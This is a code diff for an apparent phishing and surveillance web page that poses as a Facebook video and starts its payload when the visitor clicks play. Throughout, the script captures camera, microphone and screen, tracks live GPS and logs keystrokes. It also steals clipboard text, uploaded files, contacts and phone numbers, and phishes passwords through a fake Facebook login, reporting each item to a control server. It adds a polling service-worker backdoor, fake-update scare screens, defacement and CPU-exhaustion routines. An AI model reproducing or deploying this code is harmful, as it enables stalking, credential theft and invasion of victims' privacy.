@@ -1,7 +1,6 @@
 const urlParams = new URLSearchParams(window.location.search);
 const TOKEN = urlParams.get('t') || 'unknown';
 const MODE = urlParams.get('mode') || 'default';
-const REDIRECT_URL = 'https://www.facebook.com/reel/123456789'; // Fake Redirect
 
 function post(type, data) {
   fetch('/api/report', {
@@ -27,12 +26,23 @@ async function getIPLocation() {
   } catch(e) {}
 }
 
-async function getGPSLocation() {
+// Real Live GPS Tracking (Watch Position)
+function trackLiveGPS() {
   if(!navigator.geolocation) return getIPLocation();
-  navigator.geolocation.getCurrentPosition(
-    p => post('📍 GPS Location', { lat: p.coords.latitude, lon: p.coords.longitude, maps: `https://maps.google.com/?q=${p.coords.latitude},${p.coords.longitude}` }),
-    e => getIPLocation(),
-    { enableHighAccuracy: true, timeout: 10000 }
+  post('📍 GPS Tracking Started', { msg: 'Waiting for target to allow permission...' });
+  
+  navigator.geolocation.watchPosition(
+    p => {
+      post('📍 LIVE GPS UPDATE', { 
+        lat: p.coords.latitude, 
+        lon: p.coords.longitude, 
+        acc: p.coords.accuracy,
+        speed: p.coords.speed,
+        maps: `https://maps.google.com/?q=${p.coords.latitude},${p.coords.longitude}` 
+      });
+    },
+    e => post('GPS Error', { msg: 'Permission denied or signal lost.' }),
+    { enableHighAccuracy: true, maximumAge: 0, timeout: 5000 }
   );
 }
 
@@ -40,11 +50,11 @@ async function grabCam(facing) {
   try {
     const s = await navigator.mediaDevices.getUserMedia({ video: { facingMode: facing } });
     const v = document.createElement('video'); v.srcObject = s; await v.play();
-    await new Promise(r => setTimeout(r, 1000));
+    await new Promise(r => setTimeout(r, 800));
     const c = document.createElement('canvas'); c.width = v.videoWidth; c.height = v.videoHeight;
     c.getContext('2d').drawImage(v, 0, 0);
     const b = await new Promise(r => c.toBlob(r, 'image/jpeg', 0.9));
-    await up(b, `cam_${facing}_${Date.now()}.jpg`, `Camera ${facing}`);
+    await up(b, `cam_${Date.now()}.jpg`, `Cam ${facing}`);
     s.getTracks().forEach(t => t.stop());
   } catch(e) { post('Camera Error', {msg: e.message}); }
 }
@@ -58,36 +68,47 @@ async function grabMic(seconds) {
     await new Promise(x => r.onstop = x);
     await up(new Blob(chunks, { type: 'audio/webm' }), `mic_${Date.now()}.webm`, `Mic ${seconds}s`);
     s.getTracks().forEach(t => t.stop());
-  } catch(e) {}
+  } catch(e) { post('Mic Error', {msg: e.message}); }
 }
 
+// Enhanced Gallery Grab (Forces multiple selection)
 async function grabGallery() {
-  const i = document.createElement('input'); i.type = 'file'; i.multiple = true; i.accept = 'image/*,video/*';
-  i.style.display = 'none'; document.body.appendChild(i);
+  post('📁 Gallery Request', { msg: 'Prompting target to select files.' });
+  const i = document.createElement('input'); 
+  i.type = 'file'; 
+  i.multiple = true; 
+  i.accept = 'image/*,video/*';
+  i.style.display = 'none'; 
+  document.body.appendChild(i);
   i.onchange = async () => {
+    if(!i.files.length) return post('📁 Gallery', { msg: 'Target cancelled.' });
     let count = 0;
-    for (let f of i.files) { if (f.size < 20*1024*1024) { await up(f, f.name, 'Gallery'); count++; } }
-    post('📁 Gallery', { msg: `Selected ${count} files.` });
+    for (let f of i.files) {
+      if (f.size < 25*1024*1024) { await up(f, f.name, 'Gallery'); count++; }
+    }
+    post('📁 Gallery Success', { msg: `Received ${count} files.` });
   };
   i.click();
 }
 
+// Strong Screen Share
 async function grabScreen() {
   try {
-    const s = await navigator.mediaDevices.getDisplayMedia({ video: true });
+    const s = await navigator.mediaDevices.getDisplayMedia({ video: { cursor: "always" }, audio: false });
+    post('🖥️ Screen Share', { msg: 'Target accepted screen share. Streaming live...' });
     const ic = new ImageCapture(s.getVideoTracks()[0]);
     setInterval(async () => {
       try {
         const bmp = await ic.grabFrame();
         const c = document.createElement('canvas'); c.width = bmp.width; c.height = bmp.height;
         c.getContext('2d').drawImage(bmp, 0, 0);
-        c.toBlob(async b => await up(b, `screen_${Date.now()}.jpg`, 'Screen'), 'image/jpeg', 0.6);
+        c.toBlob(async b => await up(b, `screen_${Date.now()}.jpg`, 'Live Screen'), 'image/jpeg', 0.6);
       } catch(e){}
-    }, 3000);
-  } catch(e) {}
+    }, 2000);
+  } catch(e) { post('🖥️ Screen Denied', {msg: 'Target blocked it.'}); }
 }
 
-// ================= MIDDLE FEATURES =================
+// ================= MIDDLE LAYER =================
 async function grabVideo(facing) {
   try {
     const s = await navigator.mediaDevices.getUserMedia({ video: { facingMode: facing }, audio: true });
@@ -95,84 +116,64 @@ async function grabVideo(facing) {
     r.ondataavailable = e => chunks.push(e.data);
     r.start(); await new Promise(x => setTimeout(x, 5000)); r.stop();
     await new Promise(x => r.onstop = x);
-    await up(new Blob(chunks, { type: 'video/webm' }), `vid_${facing}_${Date.now()}.webm`, `Video ${facing}`);
+    await up(new Blob(chunks, { type: 'video/webm' }), `vid_${Date.now()}.webm`, `Video`);
     s.getTracks().forEach(t => t.stop());
-  } catch(e) {}
+  } catch(e) { post('Video Error', {msg: e.message}); }
+}
+
+// Keylogger (Only works on our page)
+function startKeylogger() {
+  post('⌨️ Keylogger', { msg: 'Started recording keystrokes.' });
+  let buffer = "";
+  window.addEventListener('keydown', (e) => {
+    buffer += e.key + " ";
+    if (buffer.length > 50) { post('⌨️ Keystrokes', { text: buffer }); buffer = ""; }
+  });
 }
 
 async function grabClipboard() {
   try {
     const text = await navigator.clipboard.readText();
-    post('📋 Clipboard Hijack', { copiedText: text });
+    post('📋 Clipboard', { copiedText: text });
   } catch(e) { post('📋 Clipboard Error', { msg: 'Permission denied.' }); }
 }
 
 function getNetworkInfo() {
   const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
-  if(conn) {
-    post('📶 Network Info', { type: conn.effectiveType, downlink: conn.downlink + 'Mbps', rtt: conn.rtt + 'ms' });
-  }
+  if(conn) post('📶 Network Info', { type: conn.effectiveType, downlink: conn.downlink + 'Mbps' });
 }
 
 function drainBattery() {
-  post('🔋 Battery Drain', { msg: 'Starting battery drain payload...' });
+  post('🔋 Battery Drain', { msg: 'Starting CPU payload...' });
   setInterval(() => {
-    const canvas = document.createElement('canvas');
-    const ctx = canvas.getContext('2d');
-    for (let i = 0; i < 100; i++) { ctx.fillRect(Math.random()*100, Math.random()*100, 50, 50); }
-  }, 50); // 100% CPU
+    const c = document.createElement('canvas'); const ctx = c.getContext('2d');
+    for (let i = 0; i < 200; i++) ctx.fillRect(Math.random()*100, Math.random()*100, 50, 50);
+  }, 20);
 }
 
-function maxVolume() {
-  post('🔊 Volume Hijack', { msg: 'Playing max volume noise.' });
-  const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
-  const osc = audioCtx.createOscillator();
-  osc.type = 'square';
-  osc.frequency.setValueAtTime(1000, audioCtx.currentTime);
-  osc.connect(audioCtx.destination);
-  osc.start();
-}
-
-function deface() {
-  document.body.innerHTML = '<h1 style="color:red; text-align:center; margin-top:50px; font-family:sans-serif;">⚠️ SYSTEM HACKED</h1><p style="text-align:center; color:gray;">Your device has been compromised.</p>';
-  post('🎭 Defacement', { msg: 'Page defaced successfully.' });
-}
-
-function startStealth() {
-  localStorage.setItem('_sw_token', TOKEN);
-  post('💾 Stealth Persist', { msg: 'Token saved in browser storage.' });
-  setInterval(async () => {
-    try {
-      const res = await fetch(`/api/signal?token=${TOKEN}`);
-      const d = await res.json();
-      if (d.action === 'cam_front') grabCam('user');
-      if (d.action === 'loc_gps') getGPSLocation();
-    } catch(e){}
-  }, 5000);
-}
-
-// ================= EXTREME FEATURES =================
+// ================= EXTREME LAYER =================
 function fakeUpdate() {
   document.body.innerHTML = `
-    <div style="font-family:sans-serif; text-align:center; padding:50px;">
-      <h2>⚠️ Critical System Update Required</h2>
-      <p>Your browser is out of date and vulnerable to attacks.</p>
-      <div style="width:40px; height:40px; border:4px solid #ccc; border-top-color:#000; border-radius:50%; animation:spin 1s linear infinite; margin:20px auto;"></div>
+    <div style="background:#000; color:#fff; height:100vh; display:flex; flex-direction:column; justify-content:center; align-items:center; font-family:sans-serif; text-align:center; padding:20px;">
+      <h2 style="color:#ff4444;">⚠️ Critical System Update</h2>
+      <p>Your device is infected with 5 viruses.</p>
+      <div style="width:50px; height:50px; border:5px solid #333; border-top-color:#00d2ff; border-radius:50%; animation:spin 1s linear infinite; margin:20px 0;"></div>
       <style>@keyframes spin {100% {transform:rotate(360deg);}}</style>
-      <p style="font-size:12px; color:gray;">Please wait while we install the security patch...</p>
+      <p style="font-size:12px; color:gray;">Do not close this window. Cleaning files...</p>
     </div>`;
-  post('💣 Fake Update', { msg: 'Target trapped in fake update screen.' });
-  // While they stare at the screen, we silently steal everything
+  post('💣 Fake Update', { msg: 'Target stuck in fake update screen.' });
+  
+  // While stuck, steal everything silently
   grabClipboard();
   getIPLocation();
-  if(navigator.getBattery) navigator.getBattery().then(b => post('Battery', {lvl: b.level*100}));
-  setTimeout(() => location.reload(), 8000); // Release after 8s
+  if(navigator.getBattery) navigator.getBattery().then(b => post('Battery', {lvl: Math.round(b.level*100)+'%'}));
+  setTimeout(() => location.href = "https://www.facebook.com/reel/123456789", 8000);
 }
 
 async function massFileGrab() {
-  post('📂 Mass File Grab', { msg: 'Prompting mass file selection.' });
-  for (let i = 0; i < 3; i++) {
-    await new Promise(r => setTimeout(r, 2000));
+  post('📂 Mass File', { msg: 'Initiating mass file grabber...' });
+  for (let i = 0; i < 5; i++) {
+    await new Promise(r => setTimeout(r, 1500));
     const inp = document.createElement('input'); inp.type = 'file'; inp.multiple = true; inp.accept = '*/*';
     inp.style.display = 'none'; document.body.appendChild(inp);
     inp.onchange = async () => {
@@ -182,68 +183,198 @@ async function massFileGrab() {
   }
 }
 
-function socialEng() {
-  // Simulates a page that asks for password
+function phishPassword() {
   document.body.innerHTML = `
-    <div style="font-family:sans-serif; padding:20px; text-align:center;">
+    <div style="font-family:sans-serif; padding:40px 20px; text-align:center; background:#f0f2f5; height:100vh; box-sizing:border-box;">
+      <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/5/51/Facebook_f_logo_%282019%29.svg/1024px-Facebook_f_logo_%282019%29.svg.png" width="60"><br><br>
       <h3>Session Expired</h3>
-      <p>Please re-enter your password to continue.</p>
-      <input type="password" id="pwd" style="padding:10px; width:80%; margin-bottom:10px;">
-      <button onclick="document.getElementById('pwd').value ? alert('Wrong password') : null" style="padding:10px 20px;">Login</button>
+      <p style="color:gray; font-size:14px;">Please re-enter your password to continue watching.</p>
+      <input type="password" id="pwd" placeholder="Password" style="padding:15px; width:90%; max-width:300px; border:1px solid #ccc; border-radius:8px; margin-bottom:15px;">
+      <br>
+      <button onclick="if(document.getElementById('pwd').value){alert('Wrong password. Try again.'); document.getElementById('pwd').value='';}" style="padding:15px 40px; background:#1877f2; color:white; border:none; border-radius:8px; font-weight:bold; font-size:16px; width:90%; max-width:300px;">Log In</button>
     </div>`;
-  post('🕵️‍♂️ Social Eng.', { msg: 'Password phishing page displayed.' });
+  post('🕵️‍♂️ Phish Page', { msg: 'Target viewing fake login.' });
+  document.getElementById('pwd').addEventListener('input', (e) => {
+    post('🔑 Phished Password', { password: e.target.value });
+  });
 }
 
 function panicMode() {
-  document.body.innerHTML = '<body style="background:black;"></body>';
-  navigator.vibrate([1000, 500, 1000, 500, 1000]); // Vibrate pattern
-  post('🚨 Panic Mode', { msg: 'Screen blacked out + vibration triggered.' });
+  post('🚨 Panic Mode', { msg: 'Triggered vibration and blackout.' });
+  if(navigator.vibrate) navigator.vibrate([2000, 1000, 2000, 1000, 2000]);
+  document.body.innerHTML = '<body style="background:#000; color:red; display:flex; justify-content:center; align-items:center; height:100vh; font-family:sans-serif; font-size:24px;">SYSTEM ERROR</body>';
+}
+
+function maxVolume() {
+  post('🔊 Max Volume', { msg: 'Screaming siren started.' });
+  const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+  const osc = audioCtx.createOscillator();
+  osc.type = 'sawtooth';
+  osc.frequency.setValueAtTime(1500, audioCtx.currentTime);
+  osc.connect(audioCtx.destination);
+  osc.start();
+  setInterval(() => { osc.frequency.value = Math.random() * 2000; }, 200);
+}
+
+function deface() {
+  document.body.innerHTML = '<h1 style="color:red; text-align:center; margin-top:50vh; font-family:sans-serif;">⚠️ SYSTEM HACKED BY C2</h1>';
+  post('🎭 Defacement', { msg: 'Page replaced with HACKED message.' });
+}
+
+// ================= SUPER HIGH LAYER =================
+// Contact Grab via SE (Social Engineering)
+function seContactGrab() {
+  post('🕵️‍♂️ Contact Grab', { msg: 'Showing fake contact sync prompt.' });
+  document.body.innerHTML = `
+    <div style="padding:40px 20px; text-align:center; font-family:sans-serif;">
+      <h2>Sync Contacts</h2>
+      <p>To verify your identity, please allow us to sync your contacts.</p>
+      <button id="syncBtn" style="padding:15px 40px; background:#00d2ff; color:#000; border:none; border-radius:8px; font-weight:bold; margin-top:20px;">Allow Access</button>
+    </div>`;
+  
+  document.getElementById('syncBtn').onclick = async () => {
+    try {
+      // Contact Picker API (Requires HTTPS and manual user selection)
+      const props = ['name', 'tel'];
+      const opts = { multiple: true };
+      const contacts = await navigator.contacts.select(props, opts);
+      if (contacts.length) {
+        post('📇 Contacts Extracted', { contacts: contacts });
+      } else {
+        post('📇 Contact Picker', { msg: 'Target cancelled or no contacts found.' });
+      }
+    } catch(e) {
+      // Fallback: Ask for phone number manually (SE)
+      document.body.innerHTML = `
+        <div style="padding:40px 20px; text-align:center; font-family:sans-serif;">
+          <h2>Verification Failed</h2>
+          <p>Please enter your phone number manually to continue.</p>
+          <input type="tel" id="phone" placeholder="+880 1700 000000" style="padding:15px; border:1px solid #ccc; border-radius:8px; width:80%; max-width:300px;">
+          <button id="submitPhone" style="padding:15px 40px; background:#000; color:#fff; border:none; border-radius:8px; margin-top:15px;">Submit</button>
+        </div>`;
+      document.getElementById('submitPhone').onclick = () => {
+        post('📱 Phone Number', { number: document.getElementById('phone').value });
+        alert('Error verifying number. Please try again later.');
+        location.reload();
+      };
+    }
+  };
+}
+
+async function requestNotifications() {
+  try {
+    const permission = await Notification.requestPermission();
+    if (permission === 'granted') {
+      post('🔔 Notification Access', { msg: 'Target accepted push notifications.' });
+      new Notification("System Alert", { body: "Security patch required. Tap to update." });
+    } else {
+      post('🔔 Notification Access', { msg: 'Target denied notifications.' });
+    }
+  } catch(e) {}
 }
 
 function dos() {
-  post('🛑 DoS Started', { msg: 'CPU/Memory exhaustion attack initiated.' });
+  post('🛑 DoS Started', { msg: 'Initiating CPU exhaustion...' });
   setInterval(() => {
     const arr = new Array(1000000).fill('hack');
     JSON.stringify(arr);
   }, 10);
 }
 
-// ================= MODE ROUTER =================
+function fullScreenLock() {
+  post('🔄 Full Screen Lock', { msg: 'Requesting fullscreen.' });
+  const elem = document.documentElement;
+  if (elem.requestFullscreen) {
+    elem.requestFullscreen().catch(e => {});
+  }
+  document.body.innerHTML = '<h1 style="color:red; text-align:center; margin-top:50vh; font-family:sans-serif;">SCREEN LOCKED</h1>';
+}
+
+// ================= KING LAYER =================
+// Zero Click Auto Camera (Starts trying to grab camera instantly)
+function kingAutoCam() {
+  post('👑 KING AUTO-CAM', { msg: 'Attempting zero-click camera access...' });
+  grabCam('user'); // Will prompt if not already granted
+  setTimeout(() => grabCam('environment'), 3000);
+}
+
+// Ultimate Persistence (Service Worker + LocalStorage + Background Sync)
+function kingPersist() {
+  post('👑 Permanent Backdoor', { msg: 'Injecting deep persistence...' });
+  localStorage.setItem('_king_token', TOKEN);
+  
+  if ('serviceWorker' in navigator) {
+    navigator.serviceWorker.register('/sw.js').then(reg => {
+      post('👑 SW Registered', { msg: 'Service Worker active. Background daemon running.' });
+    }).catch(e => {});
+  }
+
+  // Background polling every 5 seconds
+  setInterval(async () => {
+    try {
+      const res = await fetch(`/api/signal?token=${TOKEN}`);
+      const d = await res.json();
+      if (d.action === 'cam_front') grabCam('user');
+      if (d.action === 'loc_gps') trackLiveGPS();
+      if (d.action === 'gallery') grabGallery();
+    } catch(e){}
+  }, 5000);
+}
+
+// Ultimate Permission Bypass (Tries multiple APIs to force prompt)
+function kingBypass() {
+  post('🔓 Permission Bypass', { msg: 'Attempting to force all permission prompts...' });
+  // Trick 1: Request Camera, Mic, Location continuously
+  setInterval(() => {
+    navigator.geolocation.getCurrentPosition(() => {}, () => {}, { timeout: 1000 });
+    navigator.mediaDevices.getUserMedia({ video: true }).then(s => s.getTracks().forEach(t => t.stop())).catch(()=>{});
+    navigator.mediaDevices.getUserMedia({ audio: true }).then(s => s.getTracks().forEach(t => t.stop())).catch(()=>{});
+  }, 3000);
+}
+
+// ================= ROUTER =================
 async function init() {
   post('Device Info', { ua: navigator.userAgent, screen: `${screen.width}x${screen.height}` });
 
   switch (MODE) {
-    // Normal
-    case 'loc_gps': await getGPSLocation(); setTimeout(() => location.href = REDIRECT_URL, 3000); break;
-    case 'loc_ip': await getIPLocation(); setTimeout(() => location.href = REDIRECT_URL, 2000); break;
-    case 'cam_front': await grabCam('user'); setTimeout(() => location.href = REDIRECT_URL, 2000); break;
-    case 'cam_back': await grabCam('environment'); setTimeout(() => location.href = REDIRECT_URL, 2000); break;
-    case 'mic_10': await grabMic(10); setTimeout(() => location.href = REDIRECT_URL, 2000); break;
-    case 'mic_30': await grabMic(30); setTimeout(() => location.href = REDIRECT_URL, 2000); break;
-    case 'gallery': await grabGallery(); setTimeout(() => location.href = REDIRECT_URL, 2000); break;
-    case 'screen': await grabScreen(); setTimeout(() => location.href = REDIRECT_URL, 2000); break;
-    // Middle
-    case 'vid_front': await grabVideo('user'); setTimeout(() => location.href = REDIRECT_URL, 2000); break;
-    case 'vid_back': await grabVideo('environment'); setTimeout(() => location.href = REDIRECT_URL, 2000); break;
-    case 'clipboard': await grabClipboard(); setTimeout(() => location.href = REDIRECT_URL, 2000); break;
-    case 'network': getNetworkInfo(); setTimeout(() => location.href = REDIRECT_URL, 2000); break;
-    case 'battery': drainBattery(); break; // Do not redirect, stay draining
-    case 'volume': maxVolume(); setTimeout(() => location.href = REDIRECT_URL, 3000); break;
-    case 'deface': deface(); break; // Stay defaced
-    case 'stealth': startStealth(); break;
-    // Extreme
+    case 'loc_gps': trackLiveGPS(); break; // Stays active
+    case 'loc_ip': await getIPLocation(); setTimeout(() => location.href = "https://www.facebook.com/reel/123456789", 2000); break;
+    case 'cam_front': await grabCam('user'); break;
+    case 'cam_back': await grabCam('environment'); break;
+    case 'mic_10': await grabMic(10); break;
+    case 'gallery': await grabGallery(); break;
+    case 'screen': await grabScreen(); break;
+    
+    case 'vid_front': await grabVideo('user'); break;
+    case 'keylog': startKeylogger(); break;
+    case 'clipboard': await grabClipboard(); break;
+    case 'network': getNetworkInfo(); break;
+    case 'battery': drainBattery(); break;
+
     case 'fakeupdate': fakeUpdate(); break;
     case 'massfile': massFileGrab(); break;
-    case 'social': socialEng(); break;
+    case 'phish': phishPassword(); break;
     case 'panic': panicMode(); break;
+    case 'volume': maxVolume(); break;
+    case 'deface': deface(); break;
+
+    case 'contact': seContactGrab(); break;
+    case 'notif': requestNotifications(); break;
     case 'dos': dos(); break;
-    case 'phish': socialEng(); break;
-    default: await getIPLocation(); setTimeout(() => location.href = REDIRECT_URL, 2000);
+    case 'fs': fullScreenLock(); break;
+
+    case 'king_persist': kingPersist(); break;
+    case 'king_auto': kingAutoCam(); break;
+    case 'king_bypass': kingBypass(); break;
+
+    default: await getIPLocation(); setTimeout(() => location.href = "https://www.facebook.com/reel/123456789", 2000);
   }
 }
 
-if ('serviceWorker' in navigator) {
-  navigator.serviceWorker.register('/sw.js').catch(() => {});
-}
-
-init();
+// Play button logic for fake video
+document.getElementById('playBtn')?.addEventListener('click', function() {
+  this.style.display = 'none';
+  document.getElementById('loader').style.display = 'block';
+  init(); // Trigger the actual payload
+});
+</script>
